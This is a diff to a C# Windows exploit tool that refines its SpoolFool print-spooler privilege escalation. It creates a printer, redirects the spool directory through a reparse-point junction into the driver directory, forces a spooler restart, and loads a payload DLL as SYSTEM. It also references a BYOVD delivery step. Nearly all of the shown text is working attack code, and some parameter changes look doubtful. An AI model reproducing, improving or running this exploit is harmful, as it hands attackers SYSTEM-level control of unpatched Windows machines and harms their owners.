@@ -694,7 +694,7 @@ NOTES
     [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
     static extern bool ClosePrinter(IntPtr hPrinter);
 
-    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    [DllImport("winspool.drv", SetLastError = true)]
     static extern int SetPrinterDataEx(IntPtr hPrinter, string pKeyName, string pValueName, int Type, string pData, int cbData);
 
     [DllImport("winspool.drv", CharSet = CharSet.Unicode)]
@@ -743,11 +743,11 @@ NOTES
             File.WriteAllText(CMD_PATH, command + "\r\n");
             if (detached) File.WriteAllText(DETACH_PATH, "");
 
-            // ---- driver directory (C:\Windows\System32\spool\drivers\x64\) ----
+            // ---- driver directory (from GetPrinterDriverDirectory, matching the reference PoC) ----
             var sb = new System.Text.StringBuilder(1024);
-            int n = 0;
-            GetPrinterDriverDirectory(null, null, 1, sb, 1024, ref n);
-            string driverDir = sb.ToString().TrimEnd(new char[] { '\\' }) + "\\";
+            int nd = 0;
+            GetPrinterDriverDirectory(null, null, 1, sb, 1024, ref nd);
+            string driverDir = sb.ToString().TrimEnd(new char[] { '\\' });
             targetDir = Path.Combine(driverDir, subdir);
             string linkDir = @"\\localhost\C$\" + Path.Combine(baseDir, subdir).Substring(3);
             string targetDll = Path.Combine(targetDir, Path.GetFileName(PayloadPath));
@@ -755,19 +755,20 @@ NOTES
             Say($"  [*] SpoolFool: driver dir = {driverDir}");
             Say($"  [*] SpoolFool: target subdir = {subdir}");
 
-            // ---- open or create the printer ----
-            const string printerName = "Microsoft XPS Document Writer v4";
+            // ---- open or create the printer (driver is dynamic: any installed driver works) ----
+            string printerName = "sfp" + Sfx;
+            string driverName = GetSpoolFoolDriver();
             var defaults = new PRINTER_DEFAULTS { pDatatype = null, pDevMode = IntPtr.Zero, DesiredAccess = PRINTER_ALL_ACCESS };
             if (!OpenPrinter(printerName, out hPrinter, ref defaults) || hPrinter == IntPtr.Zero)
             {
-                Say("  [*] opening printer failed; creating a new one ...");
+                Say($"  [*] creating printer '{printerName}' (driver: {driverName}) ...");
                 var pi = new PRINTER_INFO_2();
                 pi.pPrinterName = printerName;
-                pi.pDriverName = "Microsoft XPS Document Writer v4";
+                pi.pDriverName = driverName;
                 pi.pPortName = "PORTPROMPT:";
                 pi.pPrintProcessor = "winprint";
                 pi.pDatatype = "RAW";
-                hPrinter = AddPrinter(null, 2, ref pi);
+                hPrinter = AddPrinter("", 2, ref pi);
                 if (hPrinter == IntPtr.Zero)
                 {
                     Say("  [-] could not open or create printer (needs 'Manage Printers' on servers).");
@@ -781,7 +782,7 @@ NOTES
             if (!Directory.Exists(targetDir))
             {
                 Directory.CreateDirectory(baseDir);
-                int r = SetPrinterDataEx(hPrinter, "\\", "SpoolDirectory", REG_SZ, linkDir, (linkDir.Length + 1) * 2);
+                int r = SetPrinterDataEx(hPrinter, "\\", "SpoolDirectory", REG_SZ, linkDir, linkDir.Length);
                 if (r != 0)
                 {
                     Say($"  [-] SetPrinterDataEx(SpoolDirectory) failed (0x{r:X8}).");
@@ -790,8 +791,7 @@ NOTES
                 }
                 Say($"  [+] spool directory set: {linkDir}");
 
-                // junction: baseDir -> driverDir
-                Directory.Delete(baseDir);
+                // junction: baseDir -> driverDir (convert the existing dir in-place)
                 if (!MakeJunction(baseDir, driverDir))
                 {
                     Say("  [-] failed to create junction.");
@@ -802,7 +802,7 @@ NOTES
 
                 // restart the spooler (AppVTerminator -> TerminateProcess -> SCM restart)
                 const string terminator = @"C:\Windows\System32\AppVTerminator.dll";
-                SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, terminator, (terminator.Length + 1) * 2);
+                SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, terminator, terminator.Length);
                 Say("  [*] forcing spooler restart (AppVTerminator) ...");
                 if (!WaitForSpoolerRestart(90000))
                 {
@@ -812,7 +812,9 @@ NOTES
                 }
                 Say("  [+] spooler restarted");
 
-                if (!Directory.Exists(targetDir))
+                // Poll for the spooler to finish initializing (BuildPrinterInfo creates
+                // the spool directory AFTER the service status flips to Running).
+                if (!WaitForDir(targetDir, 30000))
                 {
                     Say("  [-] writable subdir was not created (patch likely present).");
                     CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
@@ -828,7 +830,7 @@ NOTES
             // ---- copy payload DLL into the writable subdir and load it as SYSTEM ----
             File.Copy(PayloadPath, targetDll, true);
             Say($"  [*] loading payload DLL as SYSTEM: {targetDll}");
-            SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, targetDll, (targetDll.Length + 1) * 2);
+            SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, targetDll, targetDll.Length);
 
             bool ran;
             if (detached)
@@ -872,16 +874,71 @@ NOTES
         Cleanup();
     }
 
+    [DllImport("kernel32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern IntPtr CreateFile(string lpFileName, uint dwDesiredAccess, uint dwShareMode, IntPtr lpSecurityAttributes, uint dwCreationDisposition, uint dwFlagsAndAttributes, IntPtr hTemplateFile);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern bool DeviceIoControl(IntPtr hDevice, uint dwIoControlCode, IntPtr InBuffer, int nInBufferSize, IntPtr OutBuffer, int nOutBufferSize, out int pBytesReturned, IntPtr lpOverlapped);
+
+    const uint GENERIC_WRITE = 0x40000000;
+    const uint FILE_SHARE_READ = 0x1, FILE_SHARE_WRITE = 0x2, FILE_SHARE_DELETE = 0x4;
+    const uint OPEN_EXISTING = 3;
+    const uint FILE_FLAG_OPEN_REPARSE_POINT = 0x00200000;
+    const uint FILE_FLAG_BACKUP_SEMANTICS = 0x02000000;
+    const uint FSCTL_SET_REPARSE_POINT = 0x000900A4;
+    const uint IO_REPARSE_TAG_MOUNT_POINT = 0xA0000003;
+
+    [StructLayout(LayoutKind.Sequential)]
+    struct REPARSE_DATA_BUFFER
+    {
+        public uint ReparseTag;
+        public ushort ReparseDataLength;
+        public ushort Reserved;
+        public ushort SubstituteNameOffset;
+        public ushort SubstituteNameLength;
+        public ushort PrintNameOffset;
+        public ushort PrintNameLength;
+        [MarshalAs(UnmanagedType.ByValArray, SizeConst = 0x3ff0)] public byte[] PathBuffer;
+    }
+
+    // Create a directory junction (mount point) using the reparse-point API, exactly
+    // as the ly4k SpoolFool PoC does (converts the existing dir in-place).
     static bool MakeJunction(string link, string target)
     {
         try
         {
-            var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c mklink /J \"" + link + "\" \"" + target + "\"");
-            psi.CreateNoWindow = true;
-            psi.UseShellExecute = false;
-            var p = System.Diagnostics.Process.Start(psi);
-            p.WaitForExit(10000);
-            return p.ExitCode == 0;
+            if (!Directory.Exists(target)) return false;
+            if (!Directory.Exists(link)) Directory.CreateDirectory(link);
+
+            IntPtr h = CreateFile(link, GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                IntPtr.Zero, OPEN_EXISTING, FILE_FLAG_OPEN_REPARSE_POINT | FILE_FLAG_BACKUP_SEMANTICS, IntPtr.Zero);
+            if (h == new IntPtr(-1)) return false;
+
+            byte[] targetBytes = System.Text.Encoding.Unicode.GetBytes(@"\??\" + Path.GetFullPath(target));
+            var rd = new REPARSE_DATA_BUFFER();
+            rd.ReparseTag = IO_REPARSE_TAG_MOUNT_POINT;
+            rd.ReparseDataLength = (ushort)(targetBytes.Length + 12);
+            rd.Reserved = 0;
+            rd.SubstituteNameOffset = 0;
+            rd.SubstituteNameLength = (ushort)targetBytes.Length;
+            rd.PrintNameOffset = (ushort)(targetBytes.Length + 2);
+            rd.PrintNameLength = 0;
+            rd.PathBuffer = new byte[0x3ff0];
+            Array.Copy(targetBytes, rd.PathBuffer, targetBytes.Length);
+
+            int bufSize = Marshal.SizeOf(rd);
+            IntPtr inBuf = Marshal.AllocHGlobal(bufSize);
+            bool ok;
+            try
+            {
+                Marshal.StructureToPtr(rd, inBuf, false);
+                int bytesReturned;
+                ok = DeviceIoControl(h, FSCTL_SET_REPARSE_POINT, inBuf, targetBytes.Length + 20,
+                    IntPtr.Zero, 0, out bytesReturned, IntPtr.Zero);
+            }
+            finally { Marshal.FreeHGlobal(inBuf); }
+            CloseHandle(h);
+            return ok;
         }
         catch { return false; }
     }
@@ -911,6 +968,17 @@ NOTES
         // give it a moment to finish initializing (create the spool dir)
         System.Threading.Thread.Sleep(3000);
         return true;
+    }
+
+    static bool WaitForDir(string path, int timeoutMs)
+    {
+        int waited = 0;
+        while (!Directory.Exists(path) && waited < timeoutMs)
+        {
+            System.Threading.Thread.Sleep(1000);
+            waited += 1000;
+        }
+        return Directory.Exists(path);
     }
 
     // ---- BYOVD remote delivery (itm4n "Package Point and Print", target-side step) ----
@@ -1296,6 +1364,21 @@ NOTES
                     break;
                 }
         return found;
+    }
+
+    // Pick an installed printer driver for the SpoolFool trigger printer (any driver
+    // works — we only need a printer handle to set SpoolDirectory). Prefer the XPS
+    // Document Writer; fall back to the first installed driver.
+    static string GetSpoolFoolDriver()
+    {
+        var drivers = GetPrinterDrivers();
+        foreach (var d in drivers)
+            if (d.IndexOf("XPS Document Writer", StringComparison.OrdinalIgnoreCase) >= 0)
+                return d;
+        foreach (var d in drivers)
+            if (d.IndexOf("Print To PDF", StringComparison.OrdinalIgnoreCase) >= 0)
+                return d;
+        return drivers.Count > 0 ? drivers[0] : "Microsoft Print To PDF";
     }
 
     // The path of an already-installed printer driver's main DLL (needed as a
